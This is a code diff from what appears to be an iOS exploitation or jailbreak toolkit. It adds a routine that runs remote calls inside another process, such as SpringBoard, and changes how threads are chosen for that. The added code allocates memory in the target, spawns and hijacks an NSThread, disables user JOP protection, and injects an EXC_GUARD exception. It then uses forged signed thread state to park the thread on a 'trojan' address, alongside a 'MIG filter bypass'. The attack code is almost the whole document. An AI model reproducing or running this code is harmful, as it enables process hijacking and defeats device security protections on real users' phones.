@@ -2309,6 +2309,183 @@ static NSArray<NSNumber *> *collect_all_task_threads(uint64_t taskAddr) {
     return list;
 }
 
+static uint64_t rc_temp_alloc_str_table(const char *const *strs, int count, uint64_t *outPtrs)
+{
+    if (!strs || count <= 0 || !outPtrs) return 0;
+    uint8_t localBuf[256];
+    size_t offs[16];
+    if (count > 16) return 0;
+    memset(localBuf, 0, sizeof(localBuf));
+    size_t pos = 0;
+    for (int i = 0; i < count; i++) {
+        const char *s = strs[i] ?: "";
+        size_t n = strlen(s) + 1;
+        if (pos + n > sizeof(localBuf)) return 0;
+        offs[i] = pos;
+        memcpy(localBuf + pos, s, n);
+        pos += n;
+    }
+
+    uint64_t remoteBuf = do_remote_call_temp(100, "malloc", sizeof(localBuf), 0,0,0,0,0,0,0);
+    if (!g_RC_success || !remoteBuf) return 0;
+
+    for (int attempt = 0; attempt < 3; attempt++) {
+        clear_remote_shmem_cache();
+        if (!remote_write(remoteBuf, localBuf, sizeof(localBuf))) continue;
+        uint8_t verify[sizeof(localBuf)];
+        if (!remote_read(remoteBuf, verify, sizeof(localBuf))) continue;
+        if (memcmp(verify, localBuf, sizeof(localBuf)) != 0) continue;
+        size_t lastLen = strlen(strs[count - 1] ?: "");
+        uint64_t gotLen = do_remote_call_temp(100, "strlen", remoteBuf + offs[count - 1], 0,0,0,0,0,0,0);
+        if (g_RC_success && gotLen == (uint64_t)lastLen) {
+            for (int i = 0; i < count; i++) outPtrs[i] = remoteBuf + offs[i];
+            return remoteBuf;
+        }
+    }
+    do_remote_call_temp(100, "free", remoteBuf, 0,0,0,0,0,0,0);
+    return 0;
+}
+
+static bool rc_try_spawn_nsthread_call_thread(uint64_t taskAddr,
+                                             mach_port_t secondExceptionPort,
+                                             mach_exception_code_t guardCode,
+                                             bool useMigFilterBypass)
+{
+    static const char *const kNames[8] = {
+        "NSLock",
+        "NSThread",
+        "alloc",
+        "init",
+        "lock",
+        "unlock",
+        "release",
+        "detachNewThreadSelector:toTarget:withObject:"
+    };
+    uint64_t ptrs[8] = {0};
+    uint64_t strBuf = rc_temp_alloc_str_table(kNames, 8, ptrs);
+    if (!strBuf || !g_RC_success) {
+        RC_DIAG("nsThread spawn: string table alloc failed");
+        return false;
+    }
+
+    uint64_t clsNSLock   = do_remote_call_temp(100, "objc_getClass", ptrs[0], 0,0,0,0,0,0,0);
+    uint64_t clsNSThread = g_RC_success ? do_remote_call_temp(100, "objc_getClass", ptrs[1], 0,0,0,0,0,0,0) : 0;
+    uint64_t selAlloc    = g_RC_success ? do_remote_call_temp(100, "sel_registerName", ptrs[2], 0,0,0,0,0,0,0) : 0;
+    uint64_t selInit     = g_RC_success ? do_remote_call_temp(100, "sel_registerName", ptrs[3], 0,0,0,0,0,0,0) : 0;
+    uint64_t selLock     = g_RC_success ? do_remote_call_temp(100, "sel_registerName", ptrs[4], 0,0,0,0,0,0,0) : 0;
+    uint64_t selUnlock   = g_RC_success ? do_remote_call_temp(100, "sel_registerName", ptrs[5], 0,0,0,0,0,0,0) : 0;
+    uint64_t selRelease  = g_RC_success ? do_remote_call_temp(100, "sel_registerName", ptrs[6], 0,0,0,0,0,0,0) : 0;
+    uint64_t selDetach   = g_RC_success ? do_remote_call_temp(100, "sel_registerName", ptrs[7], 0,0,0,0,0,0,0) : 0;
+
+    if (!g_RC_success || clsNSLock < 0x100000000ULL || clsNSThread < 0x100000000ULL ||
+        !selAlloc || !selInit || !selLock || !selUnlock || !selRelease || !selDetach) {
+        RC_DIAG("nsThread spawn: symbol/selector resolve failed");
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    uint64_t lockAlloc = do_remote_call_temp(100, "objc_msgSend", clsNSLock, selAlloc, 0,0,0,0,0,0);
+    uint64_t lockObj   = (g_RC_success && lockAlloc >= 0x100000000ULL)
+                       ? do_remote_call_temp(100, "objc_msgSend", lockAlloc, selInit, 0,0,0,0,0,0) : 0;
+    if (!g_RC_success || lockObj < 0x100000000ULL) {
+        RC_DIAG("nsThread spawn: NSLock init failed");
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    do_remote_call_temp(100, "objc_msgSend", lockObj, selLock, 0,0,0,0,0,0);
+    if (!g_RC_success) {
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selRelease, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    NSArray<NSNumber *> *threadsBefore = collect_all_task_threads(taskAddr);
+    do_remote_call_temp(100, "objc_msgSend", clsNSThread, selDetach, selLock, lockObj, 0, 0,0,0);
+    if (!g_RC_success) {
+        RC_DIAG("nsThread spawn: detachNewThreadSelector failed");
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selUnlock, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selRelease, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    uint64_t newThreadAddr = 0;
+    for (int poll = 0; poll < 15 && !newThreadAddr; poll++) {
+        NSArray<NSNumber *> *threadsAfter = collect_all_task_threads(taskAddr);
+        for (NSNumber *n in [threadsAfter reverseObjectEnumerator]) {
+            if (![threadsBefore containsObject:n]) {
+                uint64_t a = n.unsignedLongLongValue;
+                if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && thread_get_task(a) == taskAddr) {
+                    newThreadAddr = a;
+                    break;
+                }
+            }
+        }
+        if (!newThreadAddr) usleep(20000);
+    }
+
+    if (!newThreadAddr) {
+        RC_DIAG("nsThread spawn: no new kernel thread detected (before=%lu)", (unsigned long)threadsBefore.count);
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selUnlock, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selRelease, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    // Give the detached NSThread a short window to settle inside [lockObj lock]
+    // before arming secondExceptionPort + EXC_GUARD.
+    usleep(20000);
+
+    if (useMigFilterBypass) mig_bypass_resume();
+    bool armed = rc_disable_user_jop(newThreadAddr) &&
+                 set_exception_port_on_thread(secondExceptionPort, newThreadAddr, useMigFilterBypass) &&
+                 inject_guard_exception(newThreadAddr, guardCode);
+    if (useMigFilterBypass) mig_bypass_pause();
+
+    if (!armed) {
+        RC_DIAG("nsThread spawn: arm failed on thread=0x%llx", (unsigned long long)newThreadAddr);
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selUnlock, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selRelease, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    ExceptionMessage callExc = {0};
+    bool caught = wait_exception(secondExceptionPort, &callExc, 80, false);
+    do_remote_call_temp(100, "objc_msgSend", lockObj, selUnlock, 0,0,0,0,0,0);
+    if (!caught) {
+        caught = wait_exception(secondExceptionPort, &callExc, 1500, false);
+    }
+
+    clear_guard_exception(newThreadAddr);
+    if (!caught || !exception_state_is_sane(&callExc)) {
+        RC_DIAG("nsThread spawn: wait_exception %s on thread=0x%llx",
+                caught ? "insane state" : "timeout", (unsigned long long)newThreadAddr);
+        do_remote_call_temp(100, "objc_msgSend", lockObj, selRelease, 0,0,0,0,0,0);
+        do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+        return false;
+    }
+
+    g_RC_callThreadAddr = newThreadAddr;
+    g_RC_borrowedCallThread = false;
+    memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
+
+    arm_thread_state64_internal park = callExc.threadState;
+    sign_state(g_RC_trojanThreadAddr, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
+    rc_prepare_exception_reply(newThreadAddr);
+    reply_with_state(&callExc, &park);
+
+    RC_DIAG("nsThread-park OK thread=0x%llx pc=0x%llx lr=0x%llx",
+            (unsigned long long)newThreadAddr,
+            (unsigned long long)park.__pc,
+            (unsigned long long)park.__lr);
+
+    do_remote_call_temp(100, "objc_msgSend", lockObj, selRelease, 0,0,0,0,0,0);
+    do_remote_call_temp(100, "free", strBuf, 0,0,0,0,0,0,0);
+    return true;
+}
+
 // NOTE: Do not run this function while "attaching xcode" on iOS 18+, it will make device unstable.
 int init_remote_call(const char* process, bool useMigFilterBypass) {
     clear_remote_shmem_cache();
@@ -2934,7 +3111,11 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     // MAIN at FAKE_LR → IPS SIGBUS PC=LR=0x201. Park via EXC_GUARD inject +
     // reply_with_state instead (same mechanism as creator trap; no port needed).
     bool parkedViaGuard = false;
-    if (!callThreadPort) {
+    if (!callThreadPort && ios26StubPthread) {
+        parkedViaGuard = rc_try_spawn_nsthread_call_thread(
+            g_RC_taskAddr, secondExceptionPort, guardCode, useMigFilterBypass);
+    }
+    if (!callThreadPort && !parkedViaGuard) {
         if (g_RC_threadList.count < 2) {
             RC_DIAG("no inject thread[1] — cannot build extra call thread");
             fail_after_creator_park(RemoteCallInitFailureCallThread, targetPid);
@@ -2966,7 +3147,9 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         }
     }
 
-    if (callThreadPort && createdSuspended) {
+    if (parkedViaGuard) {
+        // Synthetic NSThread is already created and parked on FAKE_PC_TROJAN.
+    } else if (callThreadPort && createdSuspended) {
         if (useMigFilterBypass)
             mig_bypass_resume();
 
@@ -3013,7 +3196,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         NSArray<NSNumber *> *allThreads = collect_all_task_threads(g_RC_taskAddr);
         NSUInteger tailWorkers = 0;
         for (NSNumber *n in [allThreads reverseObjectEnumerator]) {
-            if (tailWorkers >= 4) break;
+            if (tailWorkers >= 6) break;
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
                 ![g_RC_threadList containsObject:n] && ![candidates containsObject:n]) {
@@ -3021,14 +3204,17 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                 tailWorkers++;
             }
         }
-        for (NSNumber *n in g_RC_threadList) {
+        for (NSNumber *n in [allThreads reverseObjectEnumerator]) {
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
-                ![candidates containsObject:n]) {
+                ![g_RC_threadList containsObject:n] && ![candidates containsObject:n]) {
                 [candidates addObject:n];
             }
         }
-        for (NSNumber *n in allThreads) {
+        // Keep g_RC_threadList[1] (typically UIEventFetcher in SpringBoard) last
+        // so system/multitasking gesture handling stays alive unless no other
+        // worker thread can be borrowed.
+        for (NSNumber *n in g_RC_threadList) {
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
                 ![candidates containsObject:n]) {
